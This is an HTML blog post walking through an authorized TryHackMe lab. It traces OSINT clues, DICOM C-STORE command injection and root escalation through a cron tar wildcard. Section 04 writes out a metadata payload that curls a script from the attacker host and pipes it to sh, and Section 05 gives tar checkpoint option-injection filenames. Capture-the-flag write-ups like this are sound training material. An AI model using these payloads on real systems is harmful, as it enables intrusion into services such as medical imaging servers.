@@ -1,0 +1,274 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Complete Walkthrough | OSINT, DICOM Exploitation &amp; Linux Privilege Escalation | Ashhad Shamim</title>
+  <meta name="description" content="A Doctors Orders lab walkthrough covering OSINT, DICOM C-STORE command injection and confirmed Linux root privilege escalation through a scheduled tar backup.">
+  <link rel="canonical" href="https://ashhadshamim.com.np/blog/osint-dicom-linux-privilege-escalation.html">
+  <meta property="og:title" content="Complete Walkthrough | OSINT, DICOM Exploitation &amp; Linux Privilege Escalation">
+  <meta property="og:description" content="From OSINT clues and DICOM investigation to confirmed initial access and Linux root privilege escalation in a TryHackMe lab.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://ashhadshamim.com.np/blog/osint-dicom-linux-privilege-escalation.html">
+  <meta name="theme-color" content="#05040a">
+  <link rel="icon" type="image/png" sizes="64x64" href="../assets/favicon.png">
+  <link rel="icon" href="../assets/favicon.ico" sizes="any">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=DM+Sans:wght@400;500;600;700;800&amp;family=Manrope:wght@400;500;600;700;800&amp;display=swap">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+  <link rel="stylesheet" href="../style.css">
+  <link rel="stylesheet" href="../blog.css">
+  <script>try { const theme = localStorage.getItem('portfolio-theme'); if (theme === 'light' || theme === 'dark') document.documentElement.dataset.theme = theme; } catch (error) {}</script>
+</head>
+<body>
+  <nav class="floating-nav" aria-label="Primary navigation">
+    <a class="floating-nav-item" href="../index.html#home" aria-label="Home" data-tooltip="Home"><i class="fa-solid fa-house" aria-hidden="true"></i></a>
+    <a class="floating-nav-item" href="../index.html#about" aria-label="About" data-tooltip="About"><i class="fa-solid fa-user" aria-hidden="true"></i></a>
+    <a class="floating-nav-item" href="../index.html#skills" aria-label="Skills" data-tooltip="Skills"><i class="fa-solid fa-code" aria-hidden="true"></i></a>
+    <a class="floating-nav-item" href="../index.html#projects" aria-label="Projects" data-tooltip="Projects"><i class="fa-solid fa-briefcase" aria-hidden="true"></i></a>
+    <a class="floating-nav-item" href="../index.html#experience" aria-label="Experience" data-tooltip="Experience"><i class="fa-solid fa-compass" aria-hidden="true"></i></a>
+    <a class="floating-nav-item" href="../index.html#contact" aria-label="Contact" data-tooltip="Contact"><i class="fa-solid fa-envelope" aria-hidden="true"></i></a>
+    <a class="floating-nav-item" href="../blog.html" aria-label="Blog" data-tooltip="Blog" aria-current="page"><i class="fa-solid fa-pen-to-square" aria-hidden="true"></i></a>
+    <span class="nav-separator" aria-hidden="true"></span>
+    <a class="floating-nav-item nav-social" href="https://github.com/Ashadansari" target="_blank" rel="noopener noreferrer" aria-label="GitHub" data-tooltip="GitHub"><i class="fa-brands fa-github" aria-hidden="true"></i></a>
+    <button class="floating-nav-item theme-toggle" id="themeToggle" type="button" aria-label="Switch to light theme" title="Switch to light theme" data-tooltip="Theme"><i class="fa-solid fa-sun" aria-hidden="true"></i></button>
+  </nav>
+
+  <main class="blog-shell article-shell">
+    <header class="article-header">
+      <a class="blog-back" href="../blog.html"><i class="fa-solid fa-arrow-left" aria-hidden="true"></i> All posts</a>
+      <p class="blog-kicker">OSINT / MEDICAL IMAGING / LINUX</p>
+      <h1 class="article-title-long">Complete Walkthrough | OSINT, DICOM Exploitation &amp; Linux Privilege Escalation</h1>
+      <p class="article-deck">Following the evidence from public clues and a DICOM service to initial access and confirmed root privilege escalation.</p>
+      <div class="article-meta"><span>TryHackMe · Advent of Cyber</span><span>SQ3: Doctors Orders</span><span>Authorized lab environment</span></div>
+    </header>
+
+    <article class="article-body">
+      <aside class="article-callout">
+        <strong>Challenge status and scope</strong>
+        <span>This write-up documents the Doctors Orders lab. Initial command execution as the DICOM service user and subsequent root execution were confirmed. The user and root flag values are intentionally omitted.</span>
+        <span class="disclosure-note">The IP addresses shown are from one lab session and may change. Use only the target and AttackBox assigned to your own authorized instance. Credentials, AE Titles and answer values are omitted or redacted.</span>
+      </aside>
+
+      <section>
+        <h2>Introduction</h2>
+        <p>In this challenge, I investigated suspicious activity around Cypher Creek Medical Centre. The objective was to identify the attacker, investigate the medical imaging system, gain initial access to the target machine, and investigate privilege escalation.</p>
+        <p>The challenge brought together OSINT and social-engineering clues, web application enumeration, password reuse, DICOM protocol investigation, DICOM C-STORE command injection, Linux privilege escalation, and cron with tar wildcard behavior.</p>
+      </section>
+
+      <section>
+        <h2>01. Initial reconnaissance</h2>
+        <p>I began by identifying the open ports and services on the target assigned for this lab session.</p>
+        <pre><code>TARGET=10.49.191.246
+nmap -Pn -sV -p- "$TARGET"</code></pre>
+        <p>The scan identified three relevant services:</p>
+        <ul>
+          <li><strong>22:</strong> SSH.</li>
+          <li><strong>8080:</strong> HTTP web application served by Gunicorn.</li>
+          <li><strong>11112:</strong> DICOM medical-imaging service.</li>
+        </ul>
+        <p>I opened the web application at <code>http://10.49.191.246:8080</code>.</p>
+        <p>The web application exposed several areas to investigate, including Town Cryer, PeakBook, Trekkie, Gazette, Library, Weather and Handle Hunter. I explored them for suspicious accounts and clues.</p>
+      </section>
+
+      <section>
+        <h2>02. OSINT investigation</h2>
+        <h3>Town Cryer and the password hint</h3>
+        <p>On the Town Cryer forum, I reviewed member profiles and posts. One account drew attention with repeated references to walking near Clinic Road at night. Other profile details and public activity provided additional context.</p>
+        <p>A discussion about password managers described a pattern where someone might combine a favorite word with a year and reuse the result across services. Another post mentioned a favorite dessert. Combining the clues gave me a lead to test in the challenge.</p>
+        <h3>PeakBook</h3>
+        <p>Using the discovered credentials, I authenticated to PeakBook. The username and password are deliberately represented by placeholders:</p>
+        <pre><code>TARGET=10.49.191.246
+BASE="http://$TARGET:8080"
+JAR=/tmp/peakbook.cookies
+
+curl -sS \
+  -c "$JAR" -b "$JAR" \
+  -D /tmp/login.headers \
+  -o /tmp/login.html \
+  --data-urlencode 'login=&lt;DISCOVERED_USERNAME&gt;' \
+  --data-urlencode 'password=&lt;REDACTED&gt;' \
+  "$BASE/peakbook/"</code></pre>
+        <p>The application returned an HTTP redirect after authentication. I stored the session cookie for requests to authenticated pages.</p>
+      </section>
+
+      <section>
+        <h2>03. Recovering the DICOM configuration</h2>
+        <h3>Investigating PeakBook messages</h3>
+        <p>Inside PeakBook, I found a conversation between the compromised account and Dr Will Wellby. The conversation described blackmail: the attacker demanded continued access to the medical-imaging system and asked the doctor to photograph the DICOM configuration screen.</p>
+        <p>I saved the conversation for review:</p>
+        <pre><code>curl -sS -b "$JAR" \
+  "$BASE/peakbook/messages/11" \
+  -o /tmp/conversation.html</code></pre>
+        <h3>Downloading the attachment and extracting AE Titles</h3>
+        <p>The doctor had uploaded the requested screenshot. I downloaded the attachment and checked its file type:</p>
+        <pre><code>curl -sS -b "$JAR" \
+  "$BASE/peakbook/attachment/13" \
+  -o /tmp/dicom-destinations.png
+file /tmp/dicom-destinations.png
+tesseract /tmp/dicom-destinations.png stdout</code></pre>
+        <p>The screenshot showed two DICOM Application Entity Titles (AE Titles): a Called AE Title for the remote PACS destination and a Calling AE Title for the local X-ray console. Their actual values are omitted.</p>
+        <h3>Verifying the DICOM association</h3>
+        <pre><code>TARGET=10.49.191.246
+CALLED_AE='&lt;CALLED_AE_FROM_SCREENSHOT&gt;'
+CALLING_AE='&lt;CALLING_AE_FROM_SCREENSHOT&gt;'
+
+echoscu -v \
+  -aet "$CALLING_AE" \
+  -aec "$CALLED_AE" \
+  "$TARGET" 11112</code></pre>
+        <p>The service accepted the association and returned a successful Echo Response. This confirmed the AE Title values recovered from the screenshot.</p>
+      </section>
+
+      <section>
+        <h2>04. DICOM C-STORE command injection</h2>
+        <h3>Investigating the DICOM service</h3>
+        <p>C-STORE sends medical-imaging objects to a DICOM storage service. In this lab, the <code>InstitutionName (0008,0080)</code> metadata field was processed unsafely by the receiving service, creating a command-injection path.</p>
+        <h3>Preparing the callback</h3>
+        <p>I checked the AttackBox network interface and route to identify the address for the lab callback:</p>
+        <pre><code>ip -br -4 addr
+ip -4 route get 10.49.191.246</code></pre>
+        <p>The active interface was <code>ens5</code> with address <code>10.49.93.244/18</code>. I used that per-session address for the callback.</p>
+        <h3>Checking available DICOM tools</h3>
+        <pre><code>for cmd in dump2dcm img2dcm dcmdump storescu; do
+    command -v "$cmd" || true
+done</code></pre>
+        <p>The required DCMTK utilities were installed. Neither <code>pydicom</code> nor <code>pynetdicom</code> was available, so I used the existing DCMTK tools.</p>
+        <p>A small script at <code>/tmp/s</code> was prepared to run a command and send its output to a local HTTP callback receiver. I made it executable and started an HTTP file server on port 9998 and a callback receiver on port 9999. The receiver saved incoming data to <code>/tmp/dicom-user-result.txt</code>. When a port was already occupied, I reused the existing process rather than starting a duplicate.</p>
+        <h3>Creating the DICOM object</h3>
+        <p>I generated a minimal 1×1 BMP image at <code>/tmp/probe.bmp</code>. The first conversion attempt failed because <code>img2dcm</code> expected JPEG input by default; specifying BMP fixed it. The metadata payload used the AttackBox address assigned for this session:</p>
+        <pre><code>PAYLOAD='$(curl${IFS}http://10.49.93.244:9998/s|sh)'
+KEY=$(printf '0008,0080="%s"' "$PAYLOAD")
+
+img2dcm -v -i BMP -sc \
+  -k "$KEY" \
+  /tmp/probe.bmp /tmp/probe.dcm
+
+dcmdump +P 0008,0080 /tmp/probe.dcm</code></pre>
+        <p>The generated metadata contained the intended field value. I sent the Secondary Capture object with <code>storescu</code>:</p>
+        <pre><code>storescu -v \
+  -aet "$CALLING_AE" \
+  -aec "$CALLED_AE" \
+  "$TARGET" 11112 \
+  /tmp/probe.dcm</code></pre>
+        <p>The service returned a successful C-STORE response, and the callback receiver returned command output. That callback confirmed initial command execution under the DICOM service account. The user flag was retrieved through the same mechanism but is intentionally redacted.</p>
+      </section>
+
+      <section>
+        <h2>05. Linux privilege-escalation investigation</h2>
+        <h3>Checking the account and cron job</h3>
+        <p>After obtaining the DICOM service account, I checked its identity and inspected the scheduled backup configuration:</p>
+        <pre><code>id
+cat /etc/cron.d/orthanc-backup</code></pre>
+        <p>The configuration showed a root-run backup task scheduled every five minutes. Its script contained this operation:</p>
+        <pre><code>cd /var/lib/orthanc/archive &amp;&amp;
+tar czf /var/backups/orthanc-archive.tgz *</code></pre>
+        <p>I checked the script and permissions on the archive directory:</p>
+        <pre><code>cat /opt/cypher-imaging/bin/backup-archive.sh
+ls -ld /var/lib/orthanc/archive
+ls -la /var/lib/orthanc/archive
+test -w /var/lib/orthanc/archive &amp;&amp; echo WRITABLE || echo NOT_WRITABLE</code></pre>
+        <p>The directory was writable by the DICOM service account. The backup used an unrestricted wildcard, so specially named files could be passed to <code>tar</code> as options rather than treated as ordinary filenames.</p>
+        <h3>Preparing the tar wildcard attempt</h3>
+        <p>GNU tar supports checkpoint options, including:</p>
+        <pre><code>--checkpoint=1
+--checkpoint-action=exec=sh x</code></pre>
+        <p>I prepared an <code>x</code> script in the archive directory to run under the root backup process, collect the execution identity and root flag, and send results to the callback receiver. Alongside it, I created files named <code>--checkpoint=1</code> and <code>--checkpoint-action=exec=sh x</code> using the existing DICOM command-execution path.</p>
+        <p>The cron job ran every five minutes. I confirmed the option files and script were present, checked that cron was running, and waited for the scheduled backup and callback.</p>
+        <aside class="article-callout escalation-status">
+          <strong>Root escalation confirmed</strong>
+          <span>The callback confirmed execution as root, and I retrieved the value from <code>root.txt</code>. The flag itself remains redacted.</span>
+        </aside>
+      </section>
+
+      <figure class="dicom-journey" data-active-tab="configuration" aria-labelledby="dicom-journey-title">
+        <figcaption class="dicom-journey-heading">
+          <h3 id="dicom-journey-title">Inside the DICOM investigation</h3>
+          <p>Follow the investigation from the recovered configuration to root access.</p>
+        </figcaption>
+        <div class="dicom-tabs" role="tablist" aria-label="DICOM investigation stages">
+          <button class="dicom-tab" id="dicom-tab-configuration" type="button" role="tab" aria-controls="dicom-panel" aria-selected="true" tabindex="0" data-dicom-tab="configuration">Configuration</button>
+          <button class="dicom-tab" id="dicom-tab-metadata" type="button" role="tab" aria-controls="dicom-panel" aria-selected="false" tabindex="-1" data-dicom-tab="metadata">Metadata</button>
+          <button class="dicom-tab" id="dicom-tab-initial" type="button" role="tab" aria-controls="dicom-panel" aria-selected="false" tabindex="-1" data-dicom-tab="initial">Initial access</button>
+          <button class="dicom-tab" id="dicom-tab-root" type="button" role="tab" aria-controls="dicom-panel" aria-selected="false" tabindex="-1" data-dicom-tab="root">Root access</button>
+        </div>
+        <div class="dicom-window">
+          <div class="dicom-window-bar" aria-hidden="true">
+            <span></span><span></span><span></span>
+            <code class="dicom-window-title">DICOM / Association</code>
+          </div>
+          <div class="dicom-panel" id="dicom-panel" role="tabpanel" aria-labelledby="dicom-tab-configuration" tabindex="0" aria-live="polite" aria-atomic="true">
+            <div class="dicom-panel-content">
+              <p class="dicom-center-label">CYPHER CREEK MEDICAL CENTRE</p>
+              <div class="dicom-association">
+                <div class="dicom-node">
+                  <i class="fa-solid fa-display" aria-hidden="true"></i>
+                  <strong>X-ray console</strong>
+                  <span>Calling AE</span>
+                </div>
+                <div class="dicom-connection" aria-label="DICOM association connection">
+                  <span class="dicom-connection-line"></span>
+                  <i class="fa-solid fa-arrow-right" aria-hidden="true"></i>
+                  <span class="dicom-connection-pulse" aria-hidden="true"></span>
+                </div>
+                <div class="dicom-node">
+                  <i class="fa-solid fa-server" aria-hidden="true"></i>
+                  <strong>PACS server</strong>
+                  <span>Called AE</span>
+                </div>
+              </div>
+              <dl class="dicom-facts">
+                <div><dt>Calling AE Title</dt><dd>[REDACTED]</dd></div>
+                <div><dt>Called AE Title</dt><dd>[REDACTED]</dd></div>
+                <div><dt>Service</dt><dd>DICOM · TCP 11112</dd></div>
+              </dl>
+              <p class="dicom-status dicom-status-success"><span aria-hidden="true">●</span> Association accepted</p>
+              <p class="dicom-caption">The configuration screenshot recovered from PeakBook revealed the AE Titles required to establish the DICOM association.</p>
+            </div>
+          </div>
+        </div>
+        <noscript>
+          <div class="dicom-noscript">
+            <h4>Metadata · DICOM / Metadata inspector</h4>
+            <p>File: probe.dcm · Object type: Secondary Capture · Operation: C-STORE</p>
+            <p>(0008,0080) InstitutionName — Security finding: unsafe metadata processing. The receiving application processed untrusted metadata as part of a shell command.</p>
+            <p>Command injection vulnerability identified.</p>
+            <h4>Initial access · Investigation / Initial access</h4>
+            <p>DICOM association established; C-STORE request accepted; callback confirmed command execution under the DICOM service account; user flag captured.</p>
+            <h4>Root access · Linux / Privilege escalation</h4>
+            <p>Initial privilege: DICOM service user. Scheduled task: archive backup every five minutes. Security finding: unsafe tar wildcard. Final privilege: root. User flag and root.txt captured; values redacted.</p>
+            <p>SQ3 completed. Root access confirmed. Both challenge flags successfully recovered.</p>
+          </div>
+        </noscript>
+      </figure>
+
+      <section>
+        <h2>06. Troubleshooting notes</h2>
+        <h3>DICOM association rejected</h3>
+        <p>The default Called AE Title produced “Called AE Title Not Recognized.” The correct values came from the PeakBook attachment rather than guessing.</p>
+        <h3>Incorrect image input format</h3>
+        <p>The initial <code>img2dcm</code> conversion failed because it expected JPEG. Setting <code>-i BMP</code> matched the supplied image format.</p>
+        <h3>Terminal unexpectedly closed</h3>
+        <p>An earlier command used <code>|| exit 1</code>, which closed the interactive shell after a failure. Removing the explicit exit kept the terminal available for troubleshooting.</p>
+        <h3>Callback server conflict</h3>
+        <p>A second callback server failed with “Address already in use.” The original listener was already running, so I reused it.</p>
+        <h3>C-STORE success is not proof of command execution</h3>
+        <p>A successful C-STORE response only confirms that the service accepted the image. The callback confirmed initial command execution. I separately confirmed root access and retrieved the root flag through the callback.</p>
+      </section>
+
+      <section>
+        <h2>07. Conclusion</h2>
+        <p>This investigation combined OSINT with web and DICOM service analysis. Public clues led to challenge credentials; an authenticated PeakBook conversation exposed the DICOM configuration; and a C-STORE metadata issue led to confirmed command execution as the DICOM service account.</p>
+        <p>After initial access, I found a root-run scheduled backup using a wildcard in a directory writable by that service account. I used tar checkpoint option injection to execute the planted script when the scheduled backup ran. The callback confirmed root execution, and I retrieved the root flag.</p>
+        <p class="article-finish">SQ3 completed · User and root access confirmed</p>
+        <p class="disclosure-note">This post is a write-up of an authorized TryHackMe lab. Credentials, AE Title values, flags and answer values are omitted or redacted.</p>
+      </section>
+
+      <a class="article-return" href="../blog.html"><i class="fa-solid fa-arrow-left" aria-hidden="true"></i> Back to all posts</a>
+    </article>
+  </main>
+
+  <footer class="blog-footer"><p>© 2026 <strong>Ashhad Shamim</strong> · <a href="../index.html">Back to portfolio</a></p></footer>
+  <script src="../blog.js"></script>
+</body>
+</html>
